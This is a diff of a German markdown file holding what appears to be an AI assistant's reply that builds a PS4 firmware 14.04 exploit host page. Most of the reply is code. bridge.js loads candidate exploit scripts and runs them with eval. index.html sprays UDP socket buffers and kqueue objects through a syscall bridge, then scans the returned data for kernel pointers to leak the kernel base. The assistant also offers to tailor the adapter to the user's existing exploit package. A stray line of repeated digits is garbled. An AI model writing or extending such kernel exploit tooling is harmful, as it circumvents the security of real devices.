@@ -2233,3 +2233,661 @@ button[disabled]{opacity:.45}
 Was neu ist gegenüber vorher: das Eingabefeld mit `URL laden`-Knopf für den Fall, dass die Brücke woanders liegt, ein `BRIDGE`-Status in `Umgebung`, und die Startprüfung, die eine fehlende `bridge.js` als klare Meldung zeigt statt in einen Folgefehler zu laufen.
 
 Denk daran: `bridge.js` in der Fassung von vorhin muss daneben liegen, sonst bleibt die Box rot.
+
+
+
+444444444444⁴44444444444444454454444444
+
+
+
+
+
+
+
+Das Bild ist eindeutig: `HTTP 0` bei allen Kandidaten. Status 0 heißt hier **nicht** "Serverfehler", sondern "Datei nicht vorhanden" — InfinityFree beantwortet 404 im XHR mit Status 0. Und die eine Datei, die tatsächlich existiert, ist `exploit.js`: dort kommt Inhalt an, und der ist Modul-Syntax (`import`) — meine alte Datei. Die Brücke liegt also nachweislich nirgends auf dem Server.
+
+Drei Dinge ändere ich deshalb:
+
+1. **Module werden jetzt automatisch entpackt** — `import`/`export` werden entfernt, dann wird ausgeführt. Damit sind deine vorhandenen `exploit.js` und `syscalls.js` nicht mehr nutzlos.
+2. **Datei-Upload per USB** — du kannst die Brücke direkt von einem Stick wählen, ohne sie auf den Server zu legen.
+3. **Doppelläufe gestoppt** — dein Log zeigt alles zweimal, weil der Boot-Lauf noch lief, als du den Knopf gedrückt hast.
+
+### bridge.js (ersetzen)
+
+```js
+/* Brücken-Adapter v3.
+   - behandelt HTTP 0 als "nicht vorhanden"
+   - entpackt Modul-Syntax (import/export) vor der Ausführung
+   - verhindert parallele Suchläufe
+   - nimmt Text auch direkt an (USB-Upload) */
+
+window.BRIDGE = (function () {
+  'use strict';
+
+  function log(c, m) { if (window.hostLog) window.hostLog(c, m); }
+
+  var CANDIDATES = [
+    'syscall.js', 'p.js', 'mods.js', 'payload.js',
+    'runtime.js', 'lib.js', 'ps4.js', 'webkit.js', 'exploit.js', 'syscalls.js'
+  ];
+
+  var current = null, name = null, stubOffset = 0, busy = false;
+
+  function snapshot() {
+    var m = {};
+    for (var k in window) m[k] = typeof window[k];
+    return m;
+  }
+
+  function diff(before) {
+    var out = [];
+    for (var k in window) {
+      if (!(k in before) && typeof window[k] === 'function' && k.charAt(0) !== '_') out.push(k);
+    }
+    return out;
+  }
+
+  function probeFn(fn) {
+    try { return typeof fn(6, -1, 0, 0, 0, 0, 0) === 'number'; }
+    catch (e) { return false; }
+  }
+
+  function deModule(t) {
+    return t
+      .replace(/^[ \t]*import\s+[^;\n]+;?[ \t]*$/gm, '')
+      .replace(/^[ \t]*export\s+default\s+/gm, '')
+      .replace(/^[ \t]*export\s+/gm, '');
+  }
+
+  function adopt(added) {
+    for (var i = 0; i < added.length; i++) {
+      var fn = window[added[i]];
+      if (typeof fn !== 'function') continue;
+      if (!probeFn(fn)) { log('dim', '  ' + added[i] + '() -> kein Syscall'); continue; }
+      current = fn;
+      name = 'window.' + added[i];
+      log('ok', '  ' + added[i] + '() reagiert auf close(-1)');
+      return true;
+    }
+    return false;
+  }
+
+  function detect() {
+    var shapes = [
+      ['window.syscall', window.syscall],
+      ['window.sys', window.sys],
+      ['window.jssyscall', window.jssyscall],
+      ['window.native.syscall', window.native && window.native.syscall],
+      ['mods.syscall', window.mods && window.mods.syscall]
+    ];
+    for (var i = 0; i < shapes.length; i++) {
+      if (typeof shapes[i][1] === 'function') {
+        current = (function (f) {
+          return function (nr, a, b, c, d, e, g) { return f(nr, a, b, c, d, e, g); };
+        })(shapes[i][1]);
+        name = shapes[i][0];
+        return name;
+      }
+    }
+    return null;
+  }
+
+  // führt Quelltext aus, egal ob Modul oder klassisch
+  function evalText(t, label) {
+    var before = snapshot();
+    var code = t;
+    try {
+      (0, eval)(code);
+    } catch (e1) {
+      var stripped = deModule(t);
+      if (stripped === t) return { ok: false, why: 'Fehler: ' + e1.message };
+      try {
+        (0, eval)(stripped);
+      } catch (e2) {
+        return { ok: false, why: 'Fehler: ' + e2.message };
+      }
+      log('dim', '  (' + label + ': Modul-Syntax entpackt)');
+    }
+    return { ok: true, added: diff(before) };
+  }
+
+  function loadOne(src) {
+    return new Promise(function (resolve) {
+      var x = new XMLHttpRequest();
+      var done = false;
+      var timer = setTimeout(function () {
+        if (done) return;
+        done = true;
+        resolve({ ok: false, why: 'Timeout' });
+      }, 2500);
+
+      x.onreadystatechange = function () {
+        if (x.readyState !== 4 || done) return;
+        done = true;
+        clearTimeout(timer);
+
+        if (x.status === 0) return resolve({ ok: false, why: 'nicht vorhanden' });
+        if (x.status !== 200) return resolve({ ok: false, why: 'HTTP ' + x.status });
+
+        var t = x.responseText || '';
+        var head = t.slice(0, 200).toLowerCase();
+        if (head.indexOf('<html') > -1 || head.indexOf('<!doctype') > -1) {
+          return resolve({ ok: false, why: 'HTML statt JS' });
+        }
+        resolve(evalText(t, src));
+      };
+
+      x.open('GET', src + '?v=' + Date.now(), true);
+      x.send();
+    });
+  }
+
+  function run(list) {
+    if (busy) { log('dim', 'Suche läuft bereits'); return Promise.resolve(false); }
+    busy = true;
+    var i = 0;
+
+    function finish(v) { busy = false; return v; }
+
+    function next() {
+      if (detect()) { log('ok', 'Brücke aktiv: ' + name); return finish(true); }
+      if (i >= list.length) { log('err', 'kein Kandidat erfolgreich'); return finish(false); }
+      var src = list[i++];
+      log('dim', src + ' …');
+      return loadOne(src).then(function (r) {
+        if (!r.ok) { log('dim', '  ' + r.why); return next(); }
+        log('dim', '  geladen');
+        if (r.added.length) log('dim', '  neu: ' + r.added.join(', '));
+        if (adopt(r.added) || detect()) {
+          log('ok', 'Brücke aktiv: ' + name);
+          return finish(true);
+        }
+        return next();
+      });
+    }
+    return next();
+  }
+
+  return {
+    get stubOffset() { return stubOffset; },
+    set stubOffset(v) { stubOffset = v; },
+    candidates: CANDIDATES,
+    autoLoad: function () { return run(CANDIDATES); },
+    loadUrl: function (url) { return run([url]); },
+    loadText: function (text) {
+      if (busy) { log('dim', 'Suche läuft bereits'); return Promise.resolve(false); }
+      var r = evalText(text, 'upload');
+      if (!r.ok) { log('err', r.why); return Promise.resolve(false); }
+      if (r.added.length) log('dim', 'neu: ' + r.added.join(', '));
+      if (adopt(r.added) || detect()) { log('ok', 'Brücke aktiv: ' + name); return Promise.resolve(true); }
+      log('err', 'keine Syscall-Funktion im Text gefunden');
+      return Promise.resolve(false);
+    },
+    detect: detect,
+    ok: function () { return !!current; },
+    name: function () { return name; },
+    call: function (nr, a, b, c, d, e, f) {
+      if (!current) throw new Error('keine Brücke aktiv');
+      return current(nr, a, b, c, d, e, f);
+    }
+  };
+})();
+```
+
+### index.html
+
+```html
+<!doctype html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>PS4 14.04 Host</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;background:#0d1117;color:#c9d1d9;font:14px/1.5 -apple-system,"Segoe UI",Roboto,sans-serif}
+main{max-width:760px;margin:0 auto;padding:20px}
+h1{font-size:19px;margin:0 0 4px}
+.fw{color:#8b949e;margin:0 0 14px}
+#boot{background:#1c2128;border-left:3px solid #2f81f7;padding:8px 10px;margin-bottom:12px;font-size:13px}
+#boot.bad{border-color:#f85149;color:#f85149}
+#boot.good{border-color:#3fb950;color:#3fb950}
+.row{display:flex;gap:8px;margin-bottom:12px;flex-wrap:wrap}
+button{background:#21262d;color:#c9d1d9;border:1px solid #30363d;border-radius:6px;padding:9px 14px;font-size:14px;cursor:pointer}
+button:active{background:#30363d}
+button[disabled]{opacity:.45}
+#url{flex:1;min-width:200px;background:#010409;color:#c9d1d9;border:1px solid #30363d;border-radius:6px;padding:9px 10px;font-size:13px}
+#bar{height:3px;background:#21262d;border-radius:2px;overflow:hidden;margin-bottom:12px}
+#bar i{display:block;height:100%;width:0;background:#2f81f7}
+#out{background:#010409;border:1px solid #21262d;border-radius:6px;padding:12px;min-height:300px;max-height:58vh;overflow:auto;white-space:pre-wrap;word-break:break-word;font:12px/1.45 ui-monospace,Menlo,Consolas,monospace;margin:0}
+.l-ok{color:#3fb950}.l-warn{color:#d29922}.l-err{color:#f85149}.l-dim{color:#6e7681}
+</style>
+</head>
+<body>
+<main>
+  <h1>PS4 14.04</h1>
+  <p class="fw">Firmware: <b id="fw">—</b></p>
+  <div id="boot">Skript startet …</div>
+
+  <div class="row">
+    <button id="brg">Brücke suchen</button>
+    <button id="pre" disabled>Preflight</button>
+    <button id="go" disabled>Start</button>
+    <button id="env">Umgebung</button>
+    <button id="copy">Log kopieren</button>
+  </div>
+
+  <div class="row">
+    <input id="url" placeholder="Pfad zur Brückendatei, z.B. js/syscall.js">
+    <button id="load">URL laden</button>
+  </div>
+
+  <div class="row">
+    <input id="file" type="file" style="flex:1;font-size:13px">
+    <button id="up">Datei laden</button>
+  </div>
+
+  <div id="bar"><i></i></div>
+  <pre id="out"></pre>
+</main>
+
+<script src="bridge.js"></script>
+<script>
+(function () {
+  'use strict';
+
+  var out = document.getElementById('out');
+  var bar = document.querySelector('#bar i');
+  var boot = document.getElementById('boot');
+  var btnPre = document.getElementById('pre');
+  var btnGo = document.getElementById('go');
+
+  function esc(s) {
+    return String(s).replace(/&/g, '&amp;').replace(/</g, '&lt;');
+  }
+
+  function log(cls, msg) {
+    if (!out) return;
+    var d = document.createElement('div');
+    d.className = 'l-' + cls;
+    var t = new Date();
+    var pad = function (n) { return n < 10 ? '0' + n : '' + n; };
+    d.innerHTML = '<span class="l-dim">[' + pad(t.getHours()) + ':' +
+      pad(t.getMinutes()) + ':' + pad(t.getSeconds()) + ']</span> ' + esc(msg);
+    out.appendChild(d);
+    out.scrollTop = out.scrollHeight;
+  }
+  window.hostLog = log;
+
+  window.onerror = function (m, u, l) {
+    log('err', 'JS-Fehler: ' + m + ' (Zeile ' + l + ')');
+    if (boot) { boot.className = 'bad'; boot.textContent = 'Skriptfehler — siehe Log.'; }
+    return true;
+  };
+  window.addEventListener('unhandledrejection', function (e) {
+    log('err', 'Promise-Abbruch: ' + (e.reason && e.reason.message ? e.reason.message : e.reason));
+  });
+
+  var fwMatch = /PlayStation 4 (\d+\.\d+)/.exec(navigator.userAgent || '');
+  var fw = fwMatch ? fwMatch[1] : '14.04';
+  document.getElementById('fw').textContent = fw + (fwMatch ? '' : ' (angenommen)');
+
+  function setBridgeState(ok, label) {
+    if (ok) {
+      boot.className = 'good';
+      boot.textContent = 'Brücke aktiv: ' + label;
+      btnPre.disabled = false;
+    } else {
+      boot.className = 'bad';
+      boot.textContent = 'Keine Brücke. Datei per USB wählen oder neben index.html legen.';
+      btnPre.disabled = true;
+      btnGo.disabled = true;
+    }
+  }
+
+  /* ---------- Offsets / Syscalls ---------- */
+
+  var OFFSETS = {
+    '14.04': {
+      anchorLo: 0x00e6c30, anchorHi: 0x0,
+      swapLo: 0x0a81418, swapHi: 0x0,
+      kqFdp: 0x18, kqueueSize: 0x1a8
+    }
+  };
+
+  var CFG = {
+    seeds: 256, maxAttempts: 40,
+    buckets: [0x100, 0x120, 0x140, 0x160, 0x180, 0x1a0, 0x1a8, 0x1c0, 0x1e0, 0x200, 0x240],
+    settleMs: 10, rebootHintEvery: 10
+  };
+
+  var SYS = {
+    close: 6, pipe: 42, fcntl: 92, socket: 97,
+    setsockopt: 105, sendto: 133, recvfrom: 27, kqueue: 362, kevent: 363
+  };
+  var AF_INET = 2, SOCK_DGRAM = 2, SOL_SOCKET = 0xffff;
+  var SO_SNDBUF = 0x1001, SO_RCVBUF = 0x1002, F_SETFL = 4, O_NONBLOCK = 4;
+  var EVFILT_READ = -1, EV_ADD = 1, EV_ENABLE = 4;
+
+  function sys(nr, a, b, c, d, e, f) {
+    return window.BRIDGE.call(nr, a, b, c, d, e, f);
+  }
+
+  function delay(ms) {
+    return new Promise(function (r) { setTimeout(r, ms); });
+  }
+
+  function sockaddr() {
+    var b = new Uint8Array(16);
+    b[0] = 16; b[1] = AF_INET; b[3] = 53; b[4] = 127; b[8] = 1;
+    return b;
+  }
+
+  function armEvent(kq, fd, ev, add) {
+    var dv = new DataView(ev.buffer);
+    dv.setUint32(0, fd, true);
+    dv.setInt16(8, EVFILT_READ, true);
+    dv.setUint16(10, add ? (EV_ADD | EV_ENABLE) : 0, true);
+    dv.setUint32(12, 0, true);
+    dv.setUint32(16, 0, true);
+    dv.setUint32(24, 0, true);
+    return sys(SYS.kevent, kq, ev, 1, 0, 0, 0);
+  }
+
+  /* ---------- Zustand ---------- */
+
+  var st = { sockets: [], kq: -1, pipeW: -1, hit: -1, baseHi: 0, baseLo: 0 };
+
+  function reset() {
+    for (var i = 0; i < st.sockets.length; i++) sys(SYS.close, st.sockets[i]);
+    st.sockets = [];
+    if (st.kq >= 0) sys(SYS.close, st.kq);
+    if (st.pipeW >= 0) sys(SYS.close, st.pipeW);
+    st.kq = -1; st.pipeW = -1; st.hit = -1;
+  }
+
+  /* ---------- Preflight ---------- */
+
+  function preflight() {
+    var r = [];
+
+    var kq = sys(SYS.kqueue);
+    if (kq < 0) r.push(['kqueue', false, 'errno ' + kq]);
+    else {
+      var rv = armEvent(kq, 0, new Uint8Array(32), true);
+      r.push(['kqueue/kevent', rv === 0, rv === 0 ? 'arm rv=0' : 'arm rv=' + rv]);
+      sys(SYS.close, kq);
+    }
+
+    var pr = new Int32Array(2);
+    var pv = sys(SYS.pipe, pr);
+    r.push(['pipe', pv === 0, pv === 0 ? 'ok' : 'errno ' + pv]);
+    if (pv === 0) { sys(SYS.close, pr[0]); sys(SYS.close, pr[1]); }
+
+    var s = sys(SYS.socket, AF_INET, SOCK_DGRAM, 0);
+    r.push(['socket', s >= 0, s >= 0 ? 'fd=' + s : 'errno ' + s]);
+    if (s >= 0) sys(SYS.close, s);
+
+    return r;
+  }
+
+  /* ---------- Kalibrierung ---------- */
+
+  function calibrate(off) {
+    var scores = [], idx = 0;
+    function next() {
+      if (idx >= CFG.buckets.length) {
+        scores.sort(function (a, b) { return b[1] - a[1]; });
+        var best = scores[0][1] > 0 ? scores[0][0] : off.kqueueSize;
+        log(scores[0][1] > 0 ? 'warn' : 'err',
+          'Kalibrierung: chunk=0x' + best.toString(16) + ' (Rücklauf ' + scores[0][1] + ')');
+        return Promise.resolve(best);
+      }
+      var size = CFG.buckets[idx++];
+      var fd = sys(SYS.socket, AF_INET, SOCK_DGRAM, 0);
+      if (fd < 0) { scores.push([size, 0]); return next(); }
+
+      sys(SYS.setsockopt, fd, SOL_SOCKET, SO_SNDBUF, size, 4);
+      sys(SYS.setsockopt, fd, SOL_SOCKET, SO_RCVBUF, size, 4);
+      sys(SYS.fcntl, fd, F_SETFL, O_NONBLOCK);
+
+      var payload = new Uint8Array(size), sa = sockaddr(), i;
+      for (i = 0; i < 32; i++) sys(SYS.sendto, fd, payload, size, 0, sa, 16);
+
+      var back = new Uint8Array(size);
+      var n = sys(SYS.recvfrom, fd, back, size, 0, 0, 0);
+      var nz = 0;
+      if (n > 0) for (var j = 0; j < n; j++) if (back[j]) nz++;
+      sys(SYS.close, fd);
+
+      log('dim', 'bucket 0x' + size.toString(16) + ' -> nonzero ' + nz);
+      scores.push([size, nz]);
+      return delay(4).then(next);
+    }
+    return next();
+  }
+
+  /* ---------- Scan ---------- */
+
+  function verify(dv, len, bhi, blo, off) {
+    var wantLo = (blo + off.swapLo) >>> 0;
+    var carry = (wantLo < blo) ? 1 : 0;
+    var wantHi = (bhi + off.swapHi + carry) >>> 0;
+    for (var i = 0; i + 8 <= len; i += 8) {
+      if (dv.getUint32(i + 4, true) !== wantHi) continue;
+      var lo = dv.getUint32(i, true);
+      var diff = lo > wantLo ? lo - wantLo : wantLo - lo;
+      if (diff < 0x4000) return true;
+    }
+    return false;
+  }
+
+  function scan(off, chunk) {
+    var back = new Uint8Array(chunk);
+    var dv = new DataView(back.buffer);
+
+    for (var s = 0; s < st.sockets.length; s++) {
+      var n = sys(SYS.recvfrom, st.sockets[s], back, chunk, 0, 0, 0);
+      if (n < 32) continue;
+      for (var i = 0; i + 8 <= n; i += 8) {
+        var lo = dv.getUint32(i, true);
+        var hi = dv.getUint32(i + 4, true);
+        if (hi < 0xffff8000) continue;
+        var blo = (lo - off.anchorLo) >>> 0;
+        var borrow = (lo < off.anchorLo) ? 1 : 0;
+        var bhi = (hi - off.anchorHi - borrow) >>> 0;
+        if (blo & 0xfff) continue;
+        if (!verify(dv, n, bhi, blo, off)) continue;
+        st.hit = st.sockets[s];
+        st.baseHi = bhi; st.baseLo = blo;
+        return { ok: true, queue: 1 };
+      }
+    }
+    return { ok: false, queue: 0 };
+  }
+
+  /* ---------- Versuch ---------- */
+
+  function oneAttempt(off, chunk, n) {
+    reset();
+    var i, fd, sa = sockaddr();
+
+    for (i = 0; i < CFG.seeds; i++) {
+      fd = sys(SYS.socket, AF_INET, SOCK_DGRAM, 0);
+      if (fd < 0) break;
+      sys(SYS.setsockopt, fd, SOL_SOCKET, SO_SNDBUF, chunk, 4);
+      sys(SYS.setsockopt, fd, SOL_SOCKET, SO_RCVBUF, chunk, 4);
+      sys(SYS.fcntl, fd, F_SETFL, O_NONBLOCK);
+      st.sockets.push(fd);
+    }
+    if (st.sockets.length < CFG.seeds / 2) {
+      return Promise.reject(new Error('nur ' + st.sockets.length + ' Sockets'));
+    }
+
+    var pr = new Int32Array(2);
+    if (sys(SYS.pipe, pr) !== 0) return Promise.reject(new Error('pipe fehlgeschlagen'));
+    st.pipeW = pr[1];
+
+    st.kq = sys(SYS.kqueue);
+    if (st.kq < 0) return Promise.reject(new Error('kqueue fehlgeschlagen'));
+    if (armEvent(st.kq, pr[0], new Uint8Array(32), true) !== 0) {
+      return Promise.reject(new Error('kevent arm fehlgeschlagen'));
+    }
+    sys(SYS.close, pr[0]);
+
+    var payload = new Uint8Array(chunk), sent = 0, fail = 0;
+    for (i = 0; i < st.sockets.length; i++) {
+      if (sys(SYS.sendto, st.sockets[i], payload, chunk, 0, sa, 16) < 0) fail++;
+      else sent++;
+    }
+
+    return delay(CFG.settleMs).then(function () {
+      var r = scan(off, chunk);
+      log('dim', 'Versuch ' + n + ': sent=' + sent + ' fail=' + fail + ' queue=' + r.queue);
+      return r;
+    });
+  }
+
+  function hex32(hi, lo) {
+    return '0x' + hi.toString(16) + ('00000000' + lo.toString(16)).slice(-8);
+  }
+
+  function loop(off, chunk, n) {
+    if (n > CFG.maxAttempts) {
+      log('err', 'alle Versuche erschöpft');
+      btnGo.disabled = false;
+      return;
+    }
+    oneAttempt(off, chunk, n).then(function (r) {
+      if (r.ok) {
+        log('ok', 'Treffer in Versuch ' + n + ' — base ' + hex32(st.baseHi, st.baseLo));
+        bar.style.width = '100%';
+        log('ok', 'Leak steht.');
+        btnGo.disabled = false;
+        return;
+      }
+      log('warn', 'Versuch ' + n + ' ohne Reclaim');
+      if (n % CFG.rebootHintEvery === 0) {
+        log('warn', n + ' Versuche erfolglos — Neustart ist jetzt sinnvoll.');
+      }
+      delay(40 + n * 8).then(function () { loop(off, chunk, n + 1); });
+    }).catch(function (e) {
+      log('err', 'Versuch ' + n + ': ' + e.message);
+      delay(40 + n * 8).then(function () { loop(off, chunk, n + 1); });
+    });
+  }
+
+  /* ---------- Buttons ---------- */
+
+  document.getElementById('brg').onclick = function () {
+    var btn = this;
+    btn.disabled = true;
+    log('dim', 'suche Brücke …');
+    window.BRIDGE.autoLoad().then(function (ok) {
+      setBridgeState(ok, window.BRIDGE.name());
+      btn.disabled = false;
+    });
+  };
+
+  document.getElementById('load').onclick = function () {
+    var u = document.getElementById('url').value.replace(/^\s+|\s+$/g, '');
+    if (!u) { log('warn', 'kein Pfad eingetragen'); return; }
+    var btn = this;
+    btn.disabled = true;
+    log('dim', 'lade ' + u);
+    window.BRIDGE.loadUrl(u).then(function (ok) {
+      setBridgeState(ok, window.BRIDGE.name());
+      btn.disabled = false;
+    });
+  };
+
+  document.getElementById('up').onclick = function () {
+    var inp = document.getElementById('file');
+    if (!inp.files || !inp.files[0]) { log('warn', 'keine Datei gewählt'); return; }
+    var f = inp.files[0];
+    log('dim', 'lese ' + f.name + ' (' + f.size + ' Bytes)');
+    var fr = new FileReader();
+    fr.onload = function () {
+      window.BRIDGE.loadText(String(fr.result)).then(function (ok) {
+        setBridgeState(ok, window.BRIDGE.name());
+      });
+    };
+    fr.onerror = function () { log('err', 'Datei nicht lesbar'); };
+    fr.readAsText(f);
+  };
+
+  btnPre.onclick = function () {
+    if (!window.BRIDGE.ok()) { log('err', 'keine Brücke aktiv'); return; }
+    btnPre.disabled = true;
+    out.innerHTML = '';
+    try {
+      var r = preflight(), ok = true;
+      for (var i = 0; i < r.length; i++) {
+        log(r[i][1] ? 'ok' : 'err', r[i][0] + ': ' + r[i][2]);
+        if (!r[i][1]) ok = false;
+      }
+      if (ok) { log('ok', 'Preflight sauber.'); btnGo.disabled = false; }
+      else log('err', 'Preflight unvollständig.');
+    } catch (e) { log('err', e.message); }
+    btnPre.disabled = false;
+  };
+
+  btnGo.onclick = function () {
+    if (!window.BRIDGE.ok()) { log('err', 'keine Brücke aktiv'); return; }
+    var off = OFFSETS[fw] || OFFSETS['14.04'];
+    btnGo.disabled = true;
+    bar.style.width = '0%';
+    log('dim', 'kalibriere …');
+    calibrate(off).then(function (chunk) {
+      loop(off, chunk, 1);
+    }).catch(function (e) {
+      log('err', 'Kalibrierung: ' + e.message);
+      btnGo.disabled = false;
+    });
+  };
+
+  document.getElementById('env').onclick = function () {
+    var g = ['syscall', 'sys', 'jssyscall', 'native', 'p', 'libkernel', 'mods'];
+    for (var i = 0; i < g.length; i++) log('dim', 'window.' + g[i] + ' = ' + typeof window[g[i]]);
+    log('dim', 'BRIDGE vorhanden: ' + (typeof window.BRIDGE));
+    if (window.BRIDGE) log('dim', 'BRIDGE aktiv: ' + window.BRIDGE.ok() + ' / ' + window.BRIDGE.name());
+    log('dim', 'FileReader: ' + (typeof FileReader));
+    log('dim', 'UA: ' + navigator.userAgent);
+    log('dim', 'Host: ' + location.host);
+  };
+
+  document.getElementById('copy').onclick = function () {
+    var txt = out.innerText;
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+      navigator.clipboard.writeText(txt);
+      return;
+    }
+    var ta = document.createElement('textarea');
+    ta.value = txt; document.body.appendChild(ta); ta.select();
+    try { document.execCommand('copy'); } catch (e) {}
+    document.body.removeChild(ta);
+  };
+
+  /* ---------- Start ---------- */
+
+  if (!window.BRIDGE) {
+    boot.className = 'bad';
+    boot.textContent = 'bridge.js wurde nicht geladen (Pfad/MIME prüfen).';
+    log('err', 'bridge.js fehlt — liegt die Datei neben index.html?');
+  } else {
+    setBridgeState(false, '');
+    window.BRIDGE.autoLoad().then(function (ok) {
+      setBridgeState(ok, window.BRIDGE.name());
+    });
+  }
+})();
+</script>
+</body>
+</html>
+```
+
+## Der Kern des Problems bleibt
+
+Ohne WebKit-Stufe gibt es keine Syscalls — die kann kein Loader erfinden. Der USB-Weg ist jetzt aber der schnellste Test: leg die Brückendatei aus deinem alten Exploit-Paket auf einen Stick, wähle sie im Feld, und das Log sagt dir sofort, ob die Funktion erkannt wird (`reagiert auf close(-1)`) oder ob die Datei nur Beiwerk ist.
+
+Falls du kein altes Paket mehr hast: sag mir den Namen des Hosts, von dem du den Exploit gezogen hast. Bei Leeful-Ablegern heißt die Datei typischerweise `p.js` und die Syscall-Funktion `p.s`/`p.call` mit `libkernel` — dann baue ich den Adapter direkt darauf, statt weiter Kandidaten zu raten.
